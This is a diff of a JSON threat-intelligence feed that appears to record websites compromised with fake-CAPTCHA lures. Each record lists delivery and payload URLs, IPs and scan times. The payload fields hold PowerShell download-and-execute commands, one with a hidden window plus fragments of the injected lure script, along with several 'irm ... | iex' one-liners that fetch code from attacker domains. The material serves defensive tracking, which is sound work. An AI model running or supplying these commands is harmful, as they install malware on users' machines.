@@ -1,5 +1,38 @@
 [
   {
+    "UrlDomain": "avisosacrilico.abellopublicidad.com",
+    "DeliveryUrl": [
+      "workbrfr.com",
+      "cm.classlist.remove",
+      "modal.classlist.remove",
+      "sp.style.display",
+      "ck.style.display",
+      "dh2.style.overflow",
+      "dh2.style.overscrollbehavior",
+      "db2.style.overflow",
+      "db2.style.overscrollbehavior"
+    ],
+    "PayloadUrl": [
+      "https://workbrfr.com/952c6be8558021d9",
+      "https://workbrfr.com/d157e6a6d65ae2a6"
+    ],
+    "IP": [
+      "31.170.166.223"
+    ],
+    "Related": [
+      {
+        "Value": "https://workbrfr.com/api.php?s=8f137864b2f1fb21ec05e36ca976c7c15e57e82806022d29&amp;_v=29934737",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "powershell -nop -noni -windowstyle hidden \"&([scriptblock]::Create((iwr https://workbrfr[.]com/952c6be8558021d9 -useb).Content))\"',pf=xdReq({action:'dl',k:K,os:OS,vid:_xdvid,ref:location.href,ray:ray}).then(function(r){return r.text();}).then(function(h){return xdDec(h);}).then(function(d){redir=d.redir||'';return cmdUrl;}).catch(function(){return cmdUrl;});function waitForToken(tk){if(!tk)return;var ts=Date.now(),done=false,hidden=false;function mark(){if(!T){try{localStorage.setItem(_SK,'1');}catch(e){}}}function hideInstr(){if(hidden)return;hidden=true;var cm=root.querySelector('#cf-modal');if(cm)cm.classList.remove('active');}function pass(){if(done)return;done=true;var modal=root.querySelector('#cf-modal');if(modal)modal.classList.remove('active');var sp=root.querySelector('#cf-sp'),ck=root.querySelector('#cf-ck');if(sp)sp.style.display='none';if(ck)ck.style.display='flex';mark();setTimeout(function(){try{root.remove();}catch(e){}try{var s=document.getElementById('bw-cf-style');if(s)s.remove();}catch(e){}try{var dh2=document.documentElement,db2=document.body;if(dh2){dh2.style.overflow='';dh2.style.overscrollBehavior='';}if(db2){db2.style.overflow='';db2.style.overscrollBehavior='';}}catch(e",
+    "ResolvedDownloadUrl": [
+      "https://workbrfr.com/952c6be8558021d9"
+    ],
+    "ReportId": "cmx3ybq5c0c6p0oml8qpq57n0",
+    "ScannedAt": "2026-12-01T00:21:19.585000+00:00"
+  },
+  {
     "UrlDomain": "gazetascanner.com",
     "DeliveryUrl": [
       "workbrfr.com",
@@ -8245,87 +8278,5 @@
     ],
     "ReportId": "cmwr7pgt22e9o0omlvwxnrtf0",
     "ScannedAt": "2026-11-22T02:22:56.866000+00:00"
-  },
-  {
-    "UrlDomain": "amadvancedmarketing.com",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "93.127.179.134"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/a54d10080461e81a",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=8402fb1338daab6a166e91aa8c92a20798acfa98fb75c5a2&amp;_v=29921815",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/a54d10080461e81a'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/a54d10080461e81a"
-    ],
-    "ReportId": "cmwr4m1rl2b0o0omlqujsc9z5",
-    "ScannedAt": "2026-11-22T00:56:18.622000+00:00"
-  },
-  {
-    "UrlDomain": "cursosesferaquantica.com.br",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "93.127.179.58"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/2a045945bf71a565",
-        "Type": "payload download"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&amp;_v=29921786",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de1",
-        "Type": "Reference"
-      },
-      {
-        "Value": "https://img-codes-cloude.info/api.php?s=e10ef8de19605c32100e813253d3d24e5d4bc2d679abf1a5&_v=29921786",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/2a045945bf71a565'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/2a045945bf71a565"
-    ],
-    "ReportId": "cmwr3jq8o2aa40oml2lcavt5m",
-    "ScannedAt": "2026-11-22T00:26:30.760000+00:00"
-  },
-  {
-    "UrlDomain": "www.prenursingsmarter.com",
-    "DeliveryUrl": [
-      "img-codes-cloude.info"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "35.227.26.162"
-    ],
-    "Related": [
-      {
-        "Value": "https://img-codes-cloude.info/8db6c20bbab6276e",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'img-codes-cloude[.]info/8db6c20bbab6276e'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://img-codes-cloude.info/8db6c20bbab6276e"
-    ],
-    "ReportId": "cmwr2ypwb29gj0omlf48po5rs",
-    "ScannedAt": "2026-11-22T00:10:10.523000+00:00"
   }
 ]
